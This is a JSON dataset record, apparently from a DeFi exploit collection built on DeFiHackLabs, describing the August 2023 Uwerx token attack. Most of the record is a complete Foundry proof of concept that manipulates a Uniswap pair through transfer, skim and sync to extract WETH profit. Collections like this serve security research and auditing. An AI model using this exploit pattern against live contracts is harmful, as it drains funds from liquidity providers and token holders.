@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230802_uwerx",
+  "slug": "uwerx_faultlogic",
+  "vuln_type": "Fault logic",
+  "protocol_name": "Uwerx",
+  "attack_date": "2023-08-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Uwerx - Fault logic - Lost: ~$176ETH - Lost: ~$176ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~176 ETH\n// Attacker : https://etherscan.io/address/0x6057a831d43c395198a10cf2d7d6d6a063b1fce4\n// Attack Contract : https://etherscan.io/address/0xda2ccfc4557ba55eada3cbebd0aeffcf97fc14ca\n// Vulnerable Contract : https://etherscan.io/token/0x4306b12f8e824ce1fa9604bbd88f2ad4f0fe3c54\n// Attack Tx : https://etherscan.io/tx/0x3b19e152943f31fe0830b67315ddc89be9a066dc89174256e17bc8c2d35b5af8\n// Detail : https://explorer.phalcon.xyz/tx/eth/0x3b19e152943f31fe0830b67315ddc89be9a066dc89174256e17bc8c2d35b5af8\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/token/0x4306b12f8e824ce1fa9604bbd88f2ad4f0fe3c54\n\n// @Analysis\n// Twitter Guy : https://twitter.com/deeberiroz/status/1686683788795846657\n\ncontract ContractTest is Test {\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 WERX = IERC20(0x4306B12F8e824cE1fa9604BbD88f2AD4f0FE3c54);\n    Uni_Router_V2 Router = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n    Uni_Pair_V2 pair = Uni_Pair_V2(0xa41529982BcCCDfA1105C6f08024DF787CA758C4);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 17_826_202);\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(WERX), \"WERX\");\n        vm.label(address(Router), \"Router\");\n        vm.label(address(pair), \"pair\");\n    }\n\n    function testExploit() external {\n        // mock a flash loan for simplicity\n        deal(address(WETH), address(this), 20_000 ether);\n        WETH.approve(address(Router), type(uint256).max);\n        WERX.approve(address(Router), type(uint256).max);\n\n        pair.sync();\n\n        address[] memory path = new address[](2);\n        path[0] = address(WETH);\n        path[1] = address(WERX);\n\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            20_000 ether, 0, path, address(this), block.timestamp\n        );\n\n        WERX.transfer(address(pair), 4_429_817_738_575_912_760_684_500);\n\n        pair.skim(address(0x01));\n        pair.sync();\n\n        path[0] = address(WERX);\n        path[1] = address(WETH);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WERX.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n\n        emit log_named_decimal_uint(\n            \"Attacker WETH balance after exploit\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n\n        emit log_named_decimal_uint(\n            \"Attacker WETH balance after exploit, ETH PROFIT\",\n            WETH.balanceOf(address(this)) - 20_000 ether,\n            WETH.decimals()\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-08/Uwerx_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$176ETH"
+  }
+}
